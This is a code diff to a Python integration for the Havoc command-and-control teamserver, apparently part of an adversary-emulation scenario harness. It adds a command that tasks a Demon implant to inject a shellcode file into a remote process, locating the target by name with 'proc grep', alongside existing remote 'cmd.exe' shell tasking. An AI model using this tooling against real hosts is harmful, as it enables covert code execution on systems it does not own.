@@ -49,10 +49,13 @@ from havoc_protocol import (  # noqa: E402
     decode_console_message,
     is_active_session,
     make_login_package,
+    make_proc_grep_package,
     make_shell_command_package,
+    make_shellcode_inject_package,
     make_task_id,
     packet_event,
-    parse_shell_command,
+    parse_havoc_command,
+    parse_proc_grep_output,
     summarize_session,
 )
 
@@ -73,15 +76,14 @@ def _build_ws_url(host: str, port: int, path: str, secure: bool = True) -> str:
 def build_havoc_command(command: str) -> str:
     """Validate and normalize a Havoc scenario command line.
 
-    Havoc's standard Demon console command is ``shell <command...>``; the
-    plugin translates it into the ``Session.SendCommand`` package the Havoc
-    client sends for a piped ``cmd.exe /c`` process.
+    Supported commands are ``shell <command...>`` and
+    ``shellcode inject {x64|x86} <pid|process-name> <shellcode-file>``.
     """
     try:
-        cmdline, _shell_command = parse_shell_command(command)
+        parsed = parse_havoc_command(command)
     except ValueError as exc:
         raise CallbackError(str(exc)) from exc
-    return cmdline
+    return parsed["line"]
 
 
 @dataclass
@@ -288,6 +290,8 @@ class HavocIntegration(CallbackIntegration):
         task_id: str,
         timeout_s: float,
         base_details: dict,
+        *,
+        expect_process_output: bool = True,
     ) -> dict:
         ws = self._ws
         if ws is None:
@@ -300,6 +304,7 @@ class HavocIntegration(CallbackIntegration):
         messages: list[str] = []
         console: list[dict] = []
         saw_output = False
+        saw_message = False
         saw_error = False
         completed = False
         last_activity = time.monotonic()
@@ -309,7 +314,7 @@ class HavocIntegration(CallbackIntegration):
             remaining = deadline - now
             if remaining <= 0:
                 break
-            if (saw_output or saw_error) and (now - last_activity) >= quiet_grace:
+            if (saw_output or saw_message or saw_error) and (now - last_activity) >= quiet_grace:
                 break
             step = min(remaining, 0.25)
             started = time.monotonic()
@@ -342,42 +347,59 @@ class HavocIntegration(CallbackIntegration):
             if payload is None:
                 continue
             console.append(payload)
-            if not payload and (saw_output or saw_error):
+            if not payload and (saw_output or saw_message or saw_error):
                 # The teamserver emits an empty console message for the
                 # agent's DEMON_COMMAND_JOB_DIED completion notification.
                 completed = True
                 break
             kind = str(payload.get("Type") or "")
+            kind_lower = kind.lower()
             message = str(payload.get("Message") or "")
             output = str(payload.get("Output") or "")
+            is_error = kind_lower in {"error", "erro"}
+            command_response = False
             if output:
-                if kind.lower() in {"error", "erro"}:
+                if is_error:
                     stderr_parts.append(output)
                     saw_error = True
                 else:
                     stdout_parts.append(output)
                     saw_output = True
+                command_response = True
                 last_activity = time.monotonic()
             if message:
-                if kind.lower() in {"error", "erro"}:
+                # The teamserver interleaves transport status messages
+                # ("Send Task to Agent [..]", "Received Output [..]:") around
+                # the actual command result; keep them out of command output.
+                is_transport_status = (
+                    kind == "Good"
+                    and message.startswith(("Received Output [", "Send Task to Agent ["))
+                )
+                if is_error:
                     stderr_parts.append(message)
                     saw_error = True
+                    command_response = True
                     last_activity = time.monotonic()
-                elif not (
-                    kind == "Good"
-                    and output
-                    and message.startswith("Received Output ")
-                ):
+                elif not is_transport_status:
                     messages.append(message)
+                    saw_message = True
+                    command_response = True
+                    last_activity = time.monotonic()
+            if not expect_process_output and command_response:
+                completed = True
+                break
 
-        if not saw_output and not saw_error:
+        if not saw_output and not saw_message and not saw_error:
             raise CallbackError(
                 f"Havoc command {command!r} did not complete within {wait:g}s"
             )
         stdout = "".join(stdout_parts)
         stderr = "\n".join(part for part in stderr_parts if part)
+        info_text = "\n".join(part for part in messages if part)
         ok = not saw_error
-        output = stdout if ok else "\n".join(part for part in (stdout, stderr) if part)
+        output = "\n".join(
+            part for part in (stdout, info_text, stderr) if part
+        )
         details = {
             **base_details,
             "completed": completed,
@@ -390,41 +412,12 @@ class HavocIntegration(CallbackIntegration):
             command,
             stdout=stdout,
             stderr=stderr,
-            message=stderr if not ok else "",
+            message=stderr if not ok else info_text,
             output=output,
             **details,
         )
 
-    def execute_command(
-        self,
-        callback_id: str,
-        command: str,
-        timeout_s: float | None = None,
-        wait_for_result: bool = True,
-    ) -> dict:
-        """Send a Havoc Demon console command and wait for its output.
-
-        Scenario commands use Havoc's native console syntax; currently
-        ``shell <command...>`` is supported, which runs ``cmd.exe /c`` with its
-        output piped back through the teamserver's ``Session.Output`` events.
-        """
-        cmdline = build_havoc_command(command)
-        if not callback_id or not str(callback_id).strip():
-            raise CallbackError("Havoc callback id is required")
-        callback_id = str(callback_id)
-        task_id = make_task_id()
-        try:
-            package = make_shell_command_package(
-                self.settings.username, callback_id, cmdline, task_id
-            )
-        except ValueError as exc:
-            raise CallbackError(str(exc)) from exc
-        base_details = {
-            "demon_id": callback_id,
-            "command_line": cmdline,
-            "cmdline": cmdline,
-            "task_id": task_id,
-        }
+    def _ensure_command_connection(self) -> None:
         try:
             if self._ws is None:
                 self._connect(self.settings.sync_timeout_s)
@@ -439,18 +432,161 @@ class HavocIntegration(CallbackIntegration):
         except HavocError as exc:
             self._drop_ws()
             raise CallbackError(f"Havoc teamserver {self.url}: {exc}") from exc
+
+    def _send_package(self, package: dict) -> None:
+        ws = self._ws
+        if ws is None:
+            raise CallbackError("Havoc WebSocket is not connected")
         try:
-            ws = self._ws
-            if ws is None:
-                raise CallbackError("Havoc WebSocket is not connected")
+            ws.send_json(package)
+        except HavocConnectionClosed as exc:
+            self._drop_ws()
+            raise CallbackError(f"Havoc teamserver {self.url}: {exc}") from exc
+        except HavocError as exc:
+            self._drop_ws()
+            raise CallbackError(f"Havoc teamserver {self.url}: {exc}") from exc
+
+    def _resolve_process_pid(
+        self,
+        callback_id: str,
+        process_name: str,
+        arch: str,
+        timeout_s: float,
+    ) -> int:
+        task_id = make_task_id()
+        try:
+            package = make_proc_grep_package(
+                self.settings.username, callback_id, process_name, task_id
+            )
+        except ValueError as exc:
+            raise CallbackError(str(exc)) from exc
+        cmdline = f"proc grep {process_name}"
+        base_details = {
+            "demon_id": callback_id,
+            "command_line": cmdline,
+            "cmdline": cmdline,
+            "task_id": task_id,
+        }
+        self._send_package(package)
+        result = self._wait_for_command_output(
+            callback_id,
+            cmdline,
+            task_id,
+            timeout_s,
+            base_details,
+            expect_process_output=False,
+        )
+        if not result.get("ok"):
+            detail = result.get("stderr") or result.get("message") or "process not found"
+            raise CallbackError(
+                f"Havoc could not resolve process {process_name!r}: {detail}"
+            )
+        entries = parse_proc_grep_output(str(result.get("output") or ""))
+        if not entries:
+            entries = parse_proc_grep_output(str(result.get("stdout") or ""))
+        if not entries:
+            raise CallbackError(
+                f"Havoc process {process_name!r} not found"
+            )
+        target_name = process_name.strip().lower()
+        exact = [entry for entry in entries if str(entry.get("name", "")).strip().lower() == target_name]
+        candidates = exact or entries
+        wanted_arch = arch.lower()
+        arch_matches = [
+            entry for entry in candidates
+            if wanted_arch in str(entry.get("arch", "")).lower()
+        ]
+        if arch_matches:
+            candidates = arch_matches
+        return int(candidates[0]["pid"])
+
+    def execute_command(
+        self,
+        callback_id: str,
+        command: str,
+        timeout_s: float | None = None,
+        wait_for_result: bool = True,
+    ) -> dict:
+        """Send a Havoc Demon console command and wait for its output.
+
+        Scenario commands use Havoc's native console syntax:
+        ``shell <command...>`` and
+        ``shellcode inject {x64|x86} <pid|process-name> <shellcode-file>``.
+        Process names are resolved to a PID with ``proc grep`` before injection.
+        """
+        try:
+            parsed = parse_havoc_command(command)
+        except ValueError as exc:
+            raise CallbackError(str(exc)) from exc
+        cmdline = parsed["line"]
+        if not callback_id or not str(callback_id).strip():
+            raise CallbackError("Havoc callback id is required")
+        callback_id = str(callback_id)
+        wait = self.timeout_s if timeout_s is None else float(timeout_s)
+        task_id = make_task_id()
+        base_details = {
+            "demon_id": callback_id,
+            "command_line": cmdline,
+            "cmdline": cmdline,
+            "task_id": task_id,
+        }
+
+        shellcode_bytes: bytes | None = None
+        if parsed["verb"] == "shellcode":
+            shellcode_path = Path(str(parsed["path"])).expanduser()
+            if not shellcode_path.is_file():
+                raise CallbackError(f"Havoc shellcode file not found: {parsed['path']}")
             try:
-                ws.send_json(package)
-            except HavocConnectionClosed as exc:
-                self._drop_ws()
-                raise CallbackError(f"Havoc teamserver {self.url}: {exc}") from exc
-            except HavocError as exc:
-                self._drop_ws()
-                raise CallbackError(f"Havoc teamserver {self.url}: {exc}") from exc
+                shellcode_bytes = shellcode_path.read_bytes()
+            except OSError as exc:
+                raise CallbackError(
+                    f"Havoc could not read shellcode file {shellcode_path}: {exc}"
+                ) from exc
+            if not shellcode_bytes:
+                raise CallbackError(f"Havoc shellcode file is empty: {shellcode_path}")
+            base_details.update({
+                "shellcode_path": str(shellcode_path),
+                "shellcode_size": len(shellcode_bytes),
+                "arch": parsed["arch"],
+                "target": parsed["target"],
+            })
+
+        package: dict | None = None
+        if parsed["verb"] == "shell":
+            try:
+                package = make_shell_command_package(
+                    self.settings.username, callback_id, cmdline, task_id
+                )
+            except ValueError as exc:
+                raise CallbackError(str(exc)) from exc
+
+        try:
+            self._ensure_command_connection()
+            if parsed["verb"] == "shellcode":
+                assert shellcode_bytes is not None
+                target = str(parsed["target"]).strip()
+                if target.isdigit() and int(target) > 0:
+                    pid = int(target)
+                else:
+                    pid = self._resolve_process_pid(
+                        callback_id, target, parsed["arch"], wait
+                    )
+                base_details["pid"] = pid
+                try:
+                    package = make_shellcode_inject_package(
+                        self.settings.username,
+                        callback_id,
+                        parsed["arch"],
+                        pid,
+                        shellcode_bytes,
+                        cmdline,
+                        task_id,
+                    )
+                except ValueError as exc:
+                    raise CallbackError(str(exc)) from exc
+            if package is None:
+                raise CallbackError("Havoc command produced no package")
+            self._send_package(package)
             if not wait_for_result:
                 return self.command_result(
                     True,
@@ -459,9 +595,13 @@ class HavocIntegration(CallbackIntegration):
                     dispatched=True,
                     **base_details,
                 )
-            wait = self.timeout_s if timeout_s is None else float(timeout_s)
             return self._wait_for_command_output(
-                callback_id, cmdline, task_id, wait, base_details
+                callback_id,
+                cmdline,
+                task_id,
+                wait,
+                base_details,
+                expect_process_output=parsed["verb"] == "shell",
             )
         finally:
             self._drop_ws()
